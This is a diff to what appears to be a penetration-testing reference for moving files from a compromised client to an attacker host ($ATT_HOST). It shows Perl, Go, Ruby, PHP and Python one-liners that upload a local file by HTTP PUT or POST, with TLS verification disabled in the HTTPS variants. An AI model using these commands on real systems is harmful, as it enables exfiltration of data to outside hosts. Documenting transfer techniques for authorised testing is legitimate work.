@@ -45,7 +45,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)";
 cpan;
 ! use Env; use Env qw(URL LFILE); use LWP::UserAgent; use HTTP::Request::Common; my $ua=LWP::UserAgent->new(); my $req=HTTP::Request::Common::POST($URL,Content_Type=>"form-data",Content=>[file=>[$LFILE]]); my $res=$ua->request($req); print $res->content;
@@ -84,7 +84,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)";
 cpan;
 ! use Env; use Env qw(URL LFILE); use LWP::UserAgent; use HTTP::Request::Common; my $ua=LWP::UserAgent->new(); $ua->ssl_opts(verify_hostname=>0); $ua->ssl_opts(SSL_verify_mode=>0); my $req=HTTP::Request::Common::POST($URL,Content_Type=>"form-data",Content=>[file=>[$LFILE]]); my $res=$ua->request($req); print $res->content;
@@ -120,7 +120,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 export TMPDIR=$(pwd);
 echo "package main; import(\"net/http\"; \"os\"; \"fmt\"; \"io/ioutil\"); func main() { ulf, _ := os.Open(\"$LFILE\"); defer ulf.Close(); s, _ := ulf.Stat(); req, _ := http.NewRequest(\"PUT\",\"$URL\",ulf); req.ContentLength = s.Size(); cl := &http.Client{}; res, _ :=cl.Do(req); c, _ := ioutil.ReadAll(res.Body); fmt.Println(string(c)); }" > ul.go;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(go run ul.go;); echo "[*] REMOTE MD5 (SERVER): $res";
@@ -158,7 +158,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 export TMPDIR=$(pwd);
 echo "package main; import(\"net/http\"; \"os\"; \"fmt\"; \"io/ioutil\"; \"crypto/tls\"); func main() { ulf, _ := os.Open(\"$LFILE\"); defer ulf.Close(); s, _ := ulf.Stat(); http.DefaultTransport.(*http.Transport).TLSClientConfig = &tls.Config{InsecureSkipVerify: true}; req, _ := http.NewRequest(\"PUT\",\"$URL\",ulf); req.ContentLength = s.Size(); cl := &http.Client{}; res, _ :=cl.Do(req); c, _ := ioutil.ReadAll(res.Body); fmt.Println(string(c)); }" > ul.go;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(go run ul.go;); echo "[*] REMOTE MD5 (SERVER): $res";
@@ -190,7 +190,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)";
 irb;
 require "uri"; require "net/http"; uri=URI(ENV["URL"]); http=Net::HTTP.new(uri.host,uri.port); req=Net::HTTP::Put.new(uri.path); req.body=File.open(ENV["LFILE"],"r") {|io| io.read}; res=http.request(req); p res.body;
@@ -229,7 +229,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)";
 irb;
 require "uri"; require "net/http"; uri=URI(ENV["URL"]); https=Net::HTTP.new(uri.host,uri.port); https.use_ssl=true; https.verify_mode=OpenSSL::SSL::VERIFY_NONE; req=Net::HTTP::Put.new(uri.path); req.body=File.open(ENV["LFILE"],"r") {|io| io.read}; res=https.request(req); p res.body;
@@ -539,7 +539,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(perl -e 'use Env; use Env qw(URL LFILE); use LWP::UserAgent; use HTTP::Request::Common; $ua=LWP::UserAgent->new(); $req=HTTP::Request::Common::POST($URL,Content_Type=>"form-data",Content=>[file=>[$LFILE]]); $res=$ua->request($req); print $res->content;'); echo "[*] REMOTE MD5 (SERVER): $(echo $res | sed -n 's/^.*(MD5 \(\S*\)).*$/\1/p')";
 ```
 
@@ -575,7 +575,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(perl -e 'use Env; use Env qw(URL LFILE); use LWP::UserAgent; use HTTP::Request::Common; $ua=LWP::UserAgent->new(); $ua->ssl_opts(verify_hostname=>0); $ua->ssl_opts(SSL_verify_mode=>0); $req=HTTP::Request::Common::POST($URL,Content_Type=>"form-data",Content=>[file=>[$LFILE]]); $res=$ua->request($req); print $res->content;'); echo "[*] REMOTE MD5 (SERVER): $(echo $res | sed -n 's/^.*(MD5 \(\S*\)).*$/\1/p')";
 ```
 
@@ -605,7 +605,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(php -r '$a=array("http"=>array("method"=>"PUT","content"=>file_get_contents(getenv("LFILE")))); $c=stream_context_create($a); $res=@file_get_contents(getenv("URL"),false,$c); echo $res;'); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
@@ -641,7 +641,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(php -r '$a=array("ssl"=>array("verify_peer"=>false,"verify_peer_name"=>false,),"http"=>array("method"=>"PUT","content"=>file_get_contents(getenv("LFILE")))); $c=stream_context_create($a); $res=@file_get_contents(getenv("URL"),false,$c); echo $res;'); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
@@ -672,7 +672,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(python -c 'from os import environ as e; import requests; url=e["URL"]; file=e["LFILE"]; r=requests.put(url,data=open(file,"rb")); print(r.text);'); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
@@ -708,7 +708,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(python -c 'from os import environ as e; import requests; url=e["URL"]; file=e["LFILE"]; r=requests.put(url,data=open(file,"rb"),verify=False); print(r.text);'); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
@@ -738,7 +738,7 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=http://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(ruby -e 'require "uri"; require "net/http"; uri=URI(ENV["URL"]); http=Net::HTTP.new(uri.host,uri.port); req=Net::HTTP::Put.new(uri.path); req.body=File.open(ENV["LFILE"],"r") {|io| io.read}; res=http.request(req); p res.body;'); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
@@ -774,6 +774,6 @@ export LFILE=testfile_200MB;
 **3. [CLIENT] upload file**
 
 ```
-export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE;
+export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(ruby -e 'require "uri"; require "net/http"; uri=URI(ENV["URL"]); https=Net::HTTP.new(uri.host,uri.port); https.use_ssl=true; https.verify_mode=OpenSSL::SSL::VERIFY_NONE; req=Net::HTTP::Put.new(uri.path); req.body=File.open(ENV["LFILE"],"r") {|io| io.read}; res=https.request(req); p res.body;'); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
